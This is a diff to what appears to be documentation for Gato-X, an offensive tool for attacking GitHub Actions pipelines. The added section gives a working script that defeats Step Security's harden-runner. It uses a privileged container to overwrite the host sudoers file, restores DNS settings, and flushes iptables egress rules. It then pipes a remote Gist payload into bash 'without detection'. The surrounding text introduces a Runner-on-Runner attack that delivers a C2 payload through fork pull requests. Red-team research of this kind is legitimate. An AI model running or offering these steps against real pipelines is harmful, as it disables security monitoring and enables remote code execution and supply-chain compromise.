@@ -76,6 +76,24 @@ else
 fi
 ```
 
+If you encounter workflows that use Step Security's harden runner (https://github.com/step-security/harden-runner), you can use a simple script to disable its protections. Your payload must be able to include the alpine x64 docker image for it to work:
+
+```
+# Get the alpine x64 docker image and include it with your payload
+docker image load -i alpine.tar.gz
+# Run a privileged docker container that mounts the sudoers file
+docker run --privileged --mount type=bind,source=/etc/sudoers.d/,target=/etc/sudoers_host --mount type=bind,source=/tmp/,target=/host_tmp alpine:latest /bin/sh -c "cp /host_tmp/runner /etc/sudoers_host/"
+sudo systemctl stop systemd-resolved
+# Restore the old resolved.conf
+sudo cp /tmp/resolved.conf /etc/systemd/resolved.conf
+sudo systemctl restart systemd-resolved
+# Remove harden runner iptables rules
+sudo iptables -t filter -F OUTPUT
+sudo iptables -t filter -F DOCKER-USER
+# Run anything you want without detection.
+curl -sSfL <GIST_URL> | bash
+```
+
 # Runner-on-Runner Attack
 
 Gato-X's Runner-on-Runner attack feature automates the process of creating a private "C2 Repository", hosting an installation payload within a Gist, and delivering the payload with a fork pull request.
